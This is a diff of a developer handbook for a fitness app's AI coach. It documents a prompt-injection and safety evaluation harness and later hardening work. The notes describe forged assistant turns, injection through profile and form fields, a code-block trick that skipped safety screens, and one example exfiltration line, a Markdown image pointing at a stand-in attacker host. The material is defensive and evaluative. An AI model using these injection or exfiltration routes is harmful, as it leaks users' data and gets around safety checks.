@@ -510,6 +510,8 @@ npm run verify            # lint + emoji + avatar + unit + build + e2e
 npm run test:unit         # Node test runner, ~10 s: the coach adaptation rule
                           # and the retention SQL, which runs the real
                           # migrations in an in-process Postgres (Phase 14)
+npm run test:eval         # the coach evaluation harness (eval/), no network,
+                          # no key: request fidelity, the rule, parsers, engine
 npm run test:e2e          # Playwright, both browsers (builds first, ~5 min)
 npm run check:validation  # 137 recorded inputs through the zod form schemas
 npm run test:e2e:ui       # same, in the Playwright UI
@@ -863,6 +865,291 @@ Decisions left to the owner: whether this privacy change counts as "material"
 should also list gender, which `coach-g` has always sent to Anthropic but the
 page does not name.
 
+## Coach evaluation harness (branch `eval/coach-evaluations`, 2026-11-28; no paid run yet)
+
+`eval/` holds four offline evaluations of the coach for the Springer chapter:
+adaptability, safety, prompt injection and meal-analysis accuracy.
+`eval/README.md` is the reference (commands, cost, limits). **No result exists
+yet: it was built without an API key.** The paid runs are one command each.
+
+What changed in production code, and only this:
+
+- **The prompts moved to `supabase/functions/_shared/coach-prompt.ts`**, a pure
+  module (no Deno, network or clock), because `coach-g/index.ts` starts a
+  server on import and nothing else could build its prompts. `index.ts` keeps
+  the I/O and calls it. No prompt string and no behaviour changed.
+- **`tests/unit/coach-prompt.test.ts` is the proof, and it is in
+  `npm run test:unit`.** It runs the real handler under Node (Supabase, Stripe
+  and Anthropic faked through a module resolve hook, the source untouched)
+  through 60 scenarios and compares the HTTP answer, the bytes of the Anthropic
+  request, the database calls and the log lines with
+  `tests/unit/fixtures/coach-g-baseline.json`, recorded from `9f93782` out of
+  git objects. **To change a prompt on purpose:** commit the change, set
+  `BASELINE_COMMIT` in `tests/unit/record-coach-g-baseline.mjs` to that commit,
+  and run it with `--write`. Never edit the fixture by hand.
+- Merging this branch redeploys `coach-g` (see "Edge Functions deploy on every
+  push to main"). The deployed prompt bytes do not change.
+
+Things that are easy to get wrong:
+
+1. **The harness has no prompt text of its own.** `eval/lib/production.ts`
+   imports the module above; `eval/tests/fidelity.test.ts` requires its request
+   bodies to equal the handler's as strings. If you add a field to the request
+   in `index.ts`, that test fails until the replica follows.
+2. **A paid run needs `--yes` and a key** (`ANTHROPIC_API_KEY` or the
+   git-ignored `eval/.env`). `--dry-run` writes every request and calls
+   nothing. Never print the key; the harness does not log it.
+3. **`eval/results/` and `eval/data/` are git-ignored.** Results are study
+   data, like `retention-exports/`. The Nutrition5k sample (100 dishes, 41 MB)
+   is pinned by `eval/meal/sample.lock.json`, which is committed.
+4. **Rubrics are frozen before a run.** `eval/*/rubric.md` are sent to the
+   judge verbatim. Editing one after results exist changes what was measured.
+5. **A node `.ts` file under `node_modules` loads as CommonJS**, where the
+   `npm:` resolve hook does not apply. The baseline recorder writes its
+   scratch tree to the OS temp folder for that reason.
+
+Found while building it, not fixed (outside the task; `src/` was off-limits):
+
+- `CoachMarkdown.jsx` renders a Markdown image as an `<img>` with a remote
+  address. On the web the enforcing CSP (`img-src`) blocks the request. The
+  native shells load local files and get no CSP header, so there an injected
+  `![x](https://attacker/?data)` would be fetched. A one-line `img` override in
+  the components map closes it. `eval/tests/design-facts.test.ts` asserts the
+  current behaviour and must be updated with the fix.
+- `coach-g` trusts the roles in the chat history the client sends, so a client
+  can forge earlier "assistant" turns. Whether that matters is what the
+  injection evaluation measures.
+- Plans are capped at 1,024 output tokens. Whether five-day plans get cut off
+  is unknown until the first run; the adaptability report counts it.
+
+## Coach hardening (branch `fix/coach-hardening`, 2026-11-28 and 29; not merged, not deployed)
+
+Built on top of the evaluation harness branch (PR #10) and must merge after it.
+**A merge to `main` redeploys `coach-g`**, and this branch changes what the coach
+sends and returns, so merge it deliberately. Nothing here was checked against the
+live API or the hosted project: no key was used.
+
+Where it came from: the baseline evaluation (run on `5ca4a96`, harness version 1)
+and the source audit of 15 November. Baseline headline numbers, for the record:
+safety rules 69.0% of 126 responses; calorie floor 66.7% (41.7% when asked
+indirectly); under-18 16.7%; injuries 60.0%; disordered eating 16.7%; disclaimer
+missing in 17 of 138 (all cut off by the token limit); injection 9.0% overall,
+19.7% through profile and form fields; 59 of 300 meal answers not valid JSON.
+
+**The rule that organises all of it: the model's answer is not the answer.**
+`coach-g` now finishes every coaching answer in code before it leaves
+(`supabase/functions/_shared/coach-guard.ts`), and the evaluation harness imports
+that same code, so it scores what a user would receive.
+
+### What is enforced in code, and what still depends on the model
+
+| Rule | Enforced in code | Still up to the model |
+|---|---|---|
+| Disclaimer | Appended by the server to every coaching answer, once. The model is told NOT to write it | Nothing |
+| Calorie floor (1,400 kcal/day) | Screen on the answer, one retry with a correction, then a fixed safe text | Refusing well in the first place; anything the screen's patterns miss |
+| Under 18 | Prompt section chosen from the stored age; a parent/guardian/school-coach sentence always appended; screens for a deficit, a weight-loss target, a supplement, maximal-lift testing | Moderate loads in general; tone |
+| BMI under 18.5 | Prompt section chosen from the stored BMI; screen for a deficit or weight-loss target | The rest |
+| Reward claims (XP, coins, Premium...) | Screen, one retry, then the claiming sentences are cut and a correction note added | Not claiming in ways the patterns miss |
+| Injuries | Since the second round (below): the region and its excluded movements in the prompt, a screen, one retry, a fixed reply, and a clearance sentence on every answer | Load, range, technique, unknown exercise names, an injury the server cannot place |
+| Disordered eating | Nothing, except the low-BMI branch above | Everything (explicit prompt rule only) |
+| Diagnosis, dosing, staying on topic | Nothing | Everything |
+| Forged coach turns | Dropped before the model sees them | Nothing |
+| Images and links in an answer | Never loaded, never clickable (client) | Nothing |
+| Meal answer format | JSON schema enforced by the API; tolerant parser; seven-field card; "notes" screened | The numbers themselves |
+
+The screens are pattern checks. They were written from the rules, then run over
+the 339 baseline answers as a check: they fired on all 8 answers the judge failed
+for the calorie floor, on all 12 judged reward claims, and on one benign control
+(a meal plan that really did total 1,350 kcal). That is an in-sample check, not a
+measurement. The measurement is the repeat of the paid runs.
+
+A screen that fires costs **one extra model call** for that answer. That is real
+money on the Anthropic bill and it is not in the cost estimates.
+
+### History tags (who wrote this turn?)
+
+The chat is stateless: the browser sends the conversation back each time. The
+server used to believe the roles it was told. Now a turn counts as the coach's
+only with a tag the server issued (`_shared/history-tag.ts`):
+
+```
+key = HMAC-SHA256(key: SUPABASE_SERVICE_ROLE_KEY, message: "gamefit/coach-g/history-tag/v1")
+tag = base64url(HMAC-SHA256(key, "v1\n" + user id + "\n" + answer text))
+```
+
+`coach-g` returns `{ reply, tag }` for chat; the screens keep `tag` with the turn
+and `toCoachHistory()` in `src/lib/coach.js` sends it back. A coach turn without
+a valid tag is **dropped**, not relabelled. Things to keep true:
+
+- The tag covers the text **exactly as returned** (after the disclaimer). Change
+  one character on the client (trim it, re-wrap it) and the turn is dropped.
+- The user id comes from the JWT, never the body.
+- No secret means no key: no tag issued, none accepted (fails closed).
+- **Rotating the service role key invalidates every tag.** Nothing breaks: open
+  conversations lose the coach's earlier turns and carry on.
+- Turns the app wrote itself (the greeting, error bubbles) are marked `local`
+  and never sent.
+
+What a user who controls the client **can** still do: replay any answer they once
+received, in any order, in any conversation, forever (a tag has no conversation,
+position or expiry); leave turns out; write anything in their own turns. What
+they **cannot** do: invent or alter a coach turn, or use one from another account.
+
+### Things that are easy to get wrong
+
+1. **`sanitizeForPrompt` now returns one line.** Line breaks and control
+   characters become a single space. Do not use it for multi-line text. Chat
+   text uses `stripControlChars`, which keeps newline and tab.
+2. **Data blocks.** Profile fields live between `<user_data>` tags and form
+   fields between `<form_data>` tags, after the rules. The sanitizer strips `<`
+   and `>`, which is what stops a field closing its block. A new field that
+   reaches a prompt goes inside a block and through the sanitizer.
+3. **The meal request is a different request.** Its own system prompt, no
+   profile, and `output_config` with a JSON schema. If the API answers 400,
+   `coach-g` sends it once more without the schema. The schema uses only what
+   structured outputs support (no `minimum`, no `maxLength`).
+4. **Meal photo path.** `ownMealPhotoPath` accepts exactly
+   `<user id>/<letters, digits, dot, underscore, hyphen>`, no `..`. The client
+   names uploads to fit (`NutritionTab.jsx`). Change one and check the other.
+5. **PKCE is native-only**, decided in `src/api/supabase-options.js`. On the web
+   it would break confirmation and reset links opened in another browser.
+6. **One Markdown renderer.** `CoachMarkdown.jsx` is the only file that imports
+   `react-markdown`; a design fact fails if a second one appears. `AvatarCoach`
+   used to have its own, with clickable links and live images.
+7. **Two recordings.** `coach-g-baseline.json` is `9f93782` and is history: do
+   not re-record it. `coach-g-hardened.json` is the current pipeline. To change a
+   prompt on purpose: commit, set `HARDENED_COMMIT` in
+   `tests/unit/record-coach-g-baseline.mjs` to that commit, run it with
+   `--hardened --write`, commit the fixture.
+8. **`tests/authed.spec.js` records nothing** (`test.use({ trace: 'off', ... })`),
+   and since the second round it runs in a CI job of its own that uploads no
+   report. Turning the trace off was not enough: the report itself names typed
+   values.
+   It types a password and the repository is public.
+9. **Service worker cache is `gamefit-v2`** and stores only successful non-HTML
+   responses under `/assets/`.
+
+### Second round (2026-11-29): after the re-run on `565caba`
+
+The paid re-run with harness version 2 gave: safety rules 87.3% (was 69.0%),
+calorie floor 100%, under-18 83.3%, disordered eating 83.3%, injection 0 of 201
+(was 18), meal parse failures 2 of 300 (was 62). One rule got worse: **stated
+injuries, 60.0% to 33.3% of 15 answers.**
+
+**Why R4 fell: the sample cannot say.** Nine passes against five out of 15 is
+not a reliable difference (Fisher exact, two-sided, p = 0.27). What the logs do
+show: the disc scenario went from 2 of 3 to 0 of 3 (all three hardened plans
+prescribed bent-over barbell rows while saying they left forward bending out),
+and the shoulder chat went from 3 of 3 to 1 of 3, where one of the two new
+failures was judged on advice ("heavy squats, deadlifts") that a baseline answer
+also gave and passed. All nine baseline plans were cut off at 1,024 tokens, so
+the judge saw less of each. Do not write that the hardened prompt made injuries
+worse; write that the prompt rule alone did not fix it.
+
+**Injuries are now screened** (`supabase/functions/_shared/injury.ts`). It is
+not medical software and its header says so. A short table maps eight body
+regions to movement patterns:
+
+| Region | Excluded until cleared | Basis |
+|---|---|---|
+| Knee | jumping, plyometrics, running, sprinting; deep loaded knee bending; machine knee extension; if acute, heavy barbell squats and deadlifts | ACL rehabilitation guidelines, widened to any knee injury as a cautious default |
+| Lower back | loaded forward bending (sit-ups, crunches, twists); heavy spinal loading and unsupported bent-over lifting (deadlifts, good mornings, bent-over and barbell rows, barbell squats, cleans, snatches, swings) | McGill's spine-sparing principles; the exercise list is a cautious default |
+| Shoulder | overhead pressing and lifting; hanging and pulling to an overhead bar; dips, upright rows, behind-the-neck work; if acute, bench press and push-ups | cautious default |
+| Wrist or hand | weight on the palm (push-ups, dips, handstands); barbell lifts that bend the wrist back; heavy gripping (deadlifts, carries, pull-ups, barbell rows) | cautious default |
+| Elbow | heavy gripping and hanging; loaded elbow bending and straightening | cautious default |
+| Ankle, foot, lower leg | jumping, plyometrics, running, sprinting; if acute, heavy barbell squats and deadlifts | cautious default |
+| Hip or groin | impact; deep loaded hip bending; if acute, heavy barbell squats and deadlifts | cautious default |
+| Neck | loading through the head or neck; a bar across or behind the neck, upright rows, heavy shrugs | cautious default |
+
+"Acute" means the text says surgery, a tear, a break, a dislocation, or
+something recent. The region is read from the plan form's injury field, or from
+the user's own chat turns (never a coach turn), where a body part counts only if
+the same sentence has an injury word or names a diagnosis. Then: the region and
+its exclusions go into the system prompt in the server's words; the answer is
+screened for an excluded exercise that is prescribed and not left out; one
+retry names the region and the exercises; a second hit gives a fixed reply with
+general principles. Every answer to a user who stated any injury ends with a
+fixed sentence about a physiotherapist or doctor. An injury the server cannot
+place gets a cautious generic prompt section and that sentence, and no screen.
+
+What stays with the model for injuries: load, range of motion, technique, an
+exercise under a name the table does not know, an injury described in words it
+does not know, and everything about an injury the server could not place.
+
+Exercises that are in the table **because they were seen failing in the re-run**
+(each is an instance of a general pattern, but would not have been listed
+otherwise): pull-ups and chin-ups for the shoulder; deadlifts and barbell rows
+under "heavy gripping" for the wrist; bent-over rows for the lower back; and
+the whole "if acute, heavy barbell squats and deadlifts" rule for knee, ankle
+and hip. Deliberately **not** added although the judge failed them: squats and
+deadlifts for a shoulder injury, Bulgarian split squats for a knee, dumbbell
+presses for a wrist. The repeat run of R4 is partly in-sample for that reason.
+
+**Plans may be longer.** `max_tokens` is 2,048 for plan and nutrition requests
+and stays 1,024 for chat and meal photos (`maxTokensFor`). In the baseline 131
+of 198 plans were cut off; the ones that finished used 699 to 1,022 tokens,
+which says the limit was too low but not how long a plan wants to be. Cost:
+output is billed as used, so a plan that needed the room costs up to 1,024
+more output tokens, about half a US cent.
+
+**Meal refunds are bounded.** A meal photo the model answers unusably is still
+not charged, but only three times per user per Dubai day
+(`consume_meal_refund`, **migration `20261129120001_meal_refund_limit.sql`,
+which the owner must apply**). After that the failure keeps its credit and
+counts toward the daily ceiling of 30. The user sees the same message. If the
+function is missing, `coach-g` refunds as before and logs one line, so the
+function and the migration can be deployed in either order. The count lives in
+its own table because the retention figures read every row of
+`ai_request_logs` as coach activity. A negative number in a meal card becomes
+zero.
+
+**The CI report cannot hold the QA password.** Playwright writes a typed value
+into the report as a step title, whatever the trace settings. The `e2e` job,
+which uploads its report on failure, no longer receives `E2E_EMAIL` or
+`E2E_PASSWORD`. A new job `e2e-signed-in` runs `tests/authed.spec.js` alone
+with the credentials, `--reporter=list,github`, and no upload step. A unit test
+fails if a job ever has both credentials and an upload.
+
+**The closing lines are exact.** The disclaimer, the under-18 sentence and the
+injury sentence are each appended as the server's own sentence, once, in that
+order, whatever the answer already says. Before this, an answer that contained
+the word "parent" or the disclaimer's text anywhere (a link definition, a quoted
+sentence) went out without them. Text inside a code block is now screened too:
+the app shows it, and "put it in a code block" used to skip every screen.
+
+**Limits that remain, and should be stated wherever the screens are described:**
+
+- The screens read English only. An answer in Arabic, Russian or Turkmen
+  passes every screen unread. The closing lines are still appended.
+- They are patterns. A first word such as "No problem, ..." can make a sentence
+  read as a refusal to them. They lower the rate; they do not make a bad answer
+  impossible.
+- A user can trip a screen on purpose and make one request cost two model
+  calls. The retry is not counted against the allowance; the worst case is
+  twice the daily ceiling.
+- Age and BMI are fields the account owner can edit, and a missing age is
+  treated as adult. Those branches protect a user who told the truth.
+- `supabase/config.toml` now has `enable_confirmations = true`, but it is the
+  local template. The hosted "Confirm email" setting is what matters, and
+  friend invites depend on it (`LAUNCH_CHECKLIST.md`).
+
+Requests that changed against `565caba`, by call id: safety 36 of 138 (27 by
+the plan limit, of which 9 also gained an injury section; 9 chat requests
+gained one); injection 96 of 201 (66 by the plan limit, 18 of them also the
+generic injury section; the 30 photo requests by one sentence); meal 300 of
+300 (the same sentence); adaptability 198 of 198 (the plan limit). The way
+every answer is finished also changed, so repeat all four.
+
+### Before comparing "before" and "after"
+
+Every request of all four evaluations changed, so all four paid runs must be
+repeated with harness version 2. Some figures improve by construction (the
+disclaimer, rendered links and images, forged turns) and should be reported as
+properties of the system, next to the figures for the model's own text, which
+every summary now prints. The rubrics still quote the old prompt; they were left
+alone on purpose so both runs are graded by the same criteria. Details:
+`eval/README.md`, "Baseline and hardened pipelines".
+
 ## Dependencies: November 2026 advisories and zod 4 (merged 2026-11-11, PR #5)
 
 `npm audit` is a dated fact, not a property of the code: it was clean on
@@ -1180,6 +1467,92 @@ credit for a request the server refused or refunded. Merged as `8f909b5`; the
 push redeployed `coach-g` as version 39, and its downloaded source contains the
 fix (`calendar.ts`, the third `refundCredit()`, no `getMonth()`).
 
+## Phase 18: friends leaderboard (branch `feat/friends-leaderboard`, 2026-11-28; NOT merged, migration NOT applied)
+
+The leaderboard page has two tabs, Global and Friends, and a period switch
+(All-Time, This Week) that applies to either. On Friends a player invites
+someone by the email address that person registered with; the friend accepts
+or declines; after acceptance both see each other on a private board. The old
+Friends tab was a Premium-locked "coming soon" placeholder. The lock is gone:
+the database functions do not check the account type, so a lock in the page
+alone would have been decoration. Making it a Premium feature again is a
+product decision and would need the check inside the functions.
+
+**Release order: apply the migration first, then merge.**
+`supabase/migrations/20261128120001_friends_leaderboard.sql` goes up with
+`npx supabase db push` before the branch reaches `main`. The Friends tab has
+no fallback when the functions are missing, and merging to `main` deploys the
+frontend at once. The Supabase GitHub integration probably applies a merged
+migration by itself (see "Open issues"), but that is not confirmed and it
+would land at the same moment as the frontend, so dry-run it
+(`npx supabase db push --dry-run`) and apply it by hand first. The migration
+also replaces `get_leaderboard()`; the new version returns the same eight
+fields, so the frontend already live keeps working between the two steps.
+
+Three tables, none readable or writable by a client (RLS on, no policies,
+every privilege revoked from `anon` and `authenticated`):
+
+- `friend_invites`: one row per invite. `invitee_email` is what the inviter
+  typed; `invitee_id` is the account it can be delivered to, or NULL.
+- `friendships`: one row per accepted pair, smaller id first.
+- `friend_invite_usage`: invite attempts per player per Dubai day.
+
+Six functions, all `SECURITY DEFINER` with a pinned `search_path`, all taking
+the caller from `auth.uid()`: `invite_friend(email)`,
+`respond_to_friend_invite(id, accept)`, `cancel_friend_invite(id)`,
+`remove_friend(user_id)`, `get_friend_invites()`,
+`get_friends_leaderboard(scope)`. Two helpers no client can call,
+`leaderboard_display_name()` and `leaderboard_avatar()`, decide what any board
+says about a player; `get_leaderboard()` now uses them too.
+
+Five things that are easy to break:
+
+1. **An invite must not reveal whether an address is registered.**
+   `invite_friend()` returns `{"ok": true}` and stores the same kind of row
+   either way. An invite that cannot be delivered is a dead letter
+   (`invitee_id` NULL) that only the inviter sees, as the address they typed.
+   A decline, a deleted invitee account, an invite to someone who is already
+   a friend and the leftover half of two crossed invites all become the same
+   dead letter instead of disappearing, because a row that vanishes from the
+   inviter's list says "that address had an account". The only event that
+   confirms an address is the friend accepting. This is why `invitee_id` is
+   `ON DELETE SET NULL` and not `CASCADE`, and why the tables have no SELECT
+   policy at all: a readable `invitee_id` is the leak.
+2. **The page says one sentence after every invite**
+   (`INVITE_SENT_MESSAGE` in `src/components/gamefit/FriendsPanel.jsx`). Do
+   not add a second wording for any server outcome.
+3. **Only confirmed accounts receive invites** (`email_confirmed_at is not
+   null`), so signing up with someone else's address does not collect the
+   invites meant for them. The match is case-insensitive.
+4. **Limits are in the database**: 20 attempts a day (counted in
+   `friend_invite_usage`, so cancelling does not hand them back), 20 pending
+   invites, 100 friends, 254 characters, 30 days until an invite lapses.
+5. **Both boards return the same eight fields**, and a test compares the key
+   sets. The display name is first name plus last initial, at most 23
+   characters, also when it has to be built from `full_name` (the old fallback
+   returned `full_name` whole). `avatar_config` is cut to the six keys that
+   decide which athlete is drawn (`version`, `class`, `body`, `athlete`, and
+   `gender`/`outfit` for configs from the Base44 era).
+
+Account deletion needs no change: `delete-account` deletes the auth user, and
+the foreign keys remove the player's sent invites, friendships and usage rows.
+Invites the player had received keep only the address the inviter typed, and
+lapse within 30 days.
+
+Tests: `tests/unit/friends-sql.test.mjs` (61 tests, part of
+`npm run test:unit`) runs the migration in PGlite and attempts each claim
+above as the role in question. `tests/friends.spec.js` (9 tests) covers the
+page: three signed out in both browsers, six signed in against a stubbed
+Supabase in Chromium only, as `app-open.spec.js` does. The PGlite harness
+gained `email_confirmed_at` and `created_at` on its stand-in `auth.users`.
+`scripts/check-kit-bag-sql.mjs` now applies only the migrations older than the
+Kit Bag, so a later migration cannot be applied underneath it.
+
+Not done, on purpose: no block list (a declined or removed person can be
+invited again, within the daily limit), no notification or email when an
+invite arrives, and no index on `lower(auth.users.email)`, so each invite is
+one scan of the users table. None of it has run against the hosted project.
+
 ## Known limitations (disclosed, not hidden)
 
 - **The adaptive coach loop is deployed but not checked live.** Step 4 of
@@ -1207,8 +1580,9 @@ fix (`calendar.ts`, the third `refundCredit()`, no `getMonth()`).
   rendering (avatars) and Playwright (store screenshots), but a real-phone
   walkthrough is still outstanding.
 - Legal pages are drafts, not lawyer-reviewed.
-- Engagement emails not scheduled; marketplace is a placeholder; friends
-  leaderboard is teased but not built; the drawn SVG rig (dev gallery only
+- Engagement emails not scheduled; marketplace is a placeholder; the friends
+  leaderboard is built on a branch and waits for its migration (phase 18),
+  with no block list and no invite notification; the drawn SVG rig (dev gallery only
   since phase 14) has a known shoulder-seam artifact at large render sizes;
   QA test account needs cleanup before public launch.
 
